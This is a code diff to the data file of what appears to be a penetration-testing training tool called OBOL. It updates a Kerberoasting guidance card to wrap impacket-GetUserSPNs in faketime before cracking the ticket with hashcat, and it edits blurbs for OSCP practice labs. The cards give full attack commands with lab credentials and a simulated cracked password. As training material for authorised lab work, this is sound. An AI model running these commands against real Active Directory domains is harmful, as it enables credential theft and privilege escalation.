@@ -905,10 +905,10 @@
                 id: 'kerberoast-ok',
                 rank: '#1',
                 color: '#10b981',
-                title: 'Sync Clock, Kerberoast SPNs & Crack Ticket (GetUserSPNs + hashcat)',
-                why: 'Syncs local clock with the DC, requests TGS tickets for service accounts with SPNs, and cracks them offline with Hashcat mode 13100.',
-                fieldNote: 'ntpdate aligns Kerberos timestamps | -request fetches $krb5tgs$ hash | hashcat -m 13100 cracks Kerberos 5 TGS-REP etype 23.',
-                cmd: 'sudo ntpdate 10.10.10.70 && impacket-GetUserSPNs corp.local/svc_sql:\'SqlStart2026!\' -dc-ip 10.10.10.70 -request && hashcat -m 13100 krb5tgs.hash /usr/share/wordlists/rockyou.txt --quiet',
+                title: 'Wrap With faketime, Kerberoast SPNs & Crack Ticket (GetUserSPNs + hashcat)',
+                why: 'Applies DC clock skew per-command via faketime without mutating your system clock, requests TGS tickets for service accounts with SPNs, and cracks them offline with Hashcat mode 13100.',
+                fieldNote: 'faketime aligns Kerberos timestamps per process | -request fetches $krb5tgs$ hash | hashcat -m 13100 cracks Kerberos 5 TGS-REP etype 23.',
+                cmd: 'faketime "$(date -d "$(rdate -n -p 10.10.10.70 2>/dev/null || net time -S 10.10.10.70)" \'+%Y-%m-%d %H:%M:%S\')" impacket-GetUserSPNs corp.local/svc_sql:\'SqlStart2026!\' -dc-ip 10.10.10.70 -request && hashcat -m 13100 krb5tgs.hash /usr/share/wordlists/rockyou.txt --quiet',
                 kind: 'advance',
                 terminalOutput:
                   '2026-04-20 18:12:04 (+0000) +1420.004128 +/- 0.012s 10.10.10.70 s1 no-leap\n' +
@@ -923,7 +923,7 @@
                   { kind: 'credential.available', detail: 'corp.local\\svc_krb : KrbMaster#99 (cracked TGS)' }
                 ],
                 explain: {
-                  whatHappened: 'You synced your clock to DC01, Kerberoasted `svc_krb`, and cracked its password (`KrbMaster#99`)!',
+                  whatHappened: 'You applied per-command faketime matching DC01, Kerberoasted `svc_krb`, and cracked its password (`KrbMaster#99`)!',
                   howObolHelped: 'OBOL promoted `svc_krb : KrbMaster#99` to your active credential and unlocked Domain Admin / DCSync moves.',
                   featureSpotlight: 'Hash-to-Cleartext Chain: OBOL tracks cracked hashes and updates every downstream command with the new password.'
                 }
@@ -932,8 +932,8 @@
                 id: 'kerberoast-skew-trap',
                 rank: '#2',
                 color: '#f59e0b',
-                title: 'Run GetUserSPNs Without Syncing Clock First',
-                why: 'Requests Kerberos service tickets directly before syncing Kali\'s system clock with the Domain Controller.',
+                title: 'Run GetUserSPNs Without faketime Skew Wrapper First',
+                why: 'Requests Kerberos service tickets directly before applying faketime clock skew compensation against the Domain Controller.',
                 fieldNote: 'Kerberos rejects requests if client and DC clocks differ by more than 5 minutes.',
                 cmd: 'impacket-GetUserSPNs corp.local/svc_sql:\'SqlStart2026!\' -dc-ip 10.10.10.70 -request',
                 kind: 'doctor',
@@ -943,7 +943,7 @@
                 doctor: {
                   title: 'Field Doctor: KRB_AP_ERR_SKEW (Kerberos Clock Skew Too Great)',
                   diagnosis: 'Active Directory Kerberos rejected the ticket request because your Kali clock differs from DC01\'s clock by more than 5 minutes.',
-                  fix: 'Run `sudo ntpdate 10.10.10.70` first! Use Card #1 (which syncs the clock with `ntpdate` and then runs `GetUserSPNs`).'
+                  fix: 'Run `ntpsec-ntpdate -q 10.10.10.70 || rdate -n -p 10.10.10.70` and wrap with `faketime`! Use Card #1 (which wraps `GetUserSPNs` cleanly with `faketime` without changing your VM clock).'
                 }
               },
               {
@@ -1101,7 +1101,7 @@
         free: false,
         color: '#f59e0b',
         badge: 'Official OSCP Track',
-        blurb: 'OffSec\'s official Penetration Testing with Kali Linux curriculum and Challenge Labs (Medtech, Relia, Skylark, and OSCP A/B/C practice sets). Best taken after you already have solid fundamentals from HTB/THM/TCM.'
+        blurb: 'OffSec\'s official Penetration Testing with Kali Linux curriculum and Challenge Labs (multi-subnet Active Directory labs, and OSCP A/B/C practice sets). Best taken after you already have solid fundamentals from HTB/THM/TCM.'
       },
       {
         name: 'SANS SEC560 (GPEN)',
@@ -1363,7 +1363,7 @@
           domain: 'corp.local',
           note: 'Pre-populates a 6-host OSCP practice layout (3 standalones + 3-host AD set) with dummy IPs you can swap for your lab targets.'
         },
-        listNote: 'Recommended Practice Ranges: OffSec PEN-200 Challenge Labs (Medtech, Relia, Skylark, OSCP A/B/C), OffSec Proving Grounds Practice, and Lainkusanagi / TJNull curated multi-platform lists.'
+        listNote: 'Recommended Practice Ranges: OffSec PEN-200 Challenge Labs (multi-subnet Active Directory labs, OSCP A/B/C), OffSec Proving Grounds Practice, and Lainkusanagi / TJNull curated multi-platform lists.'
       },
       {
         id: 'cpts',
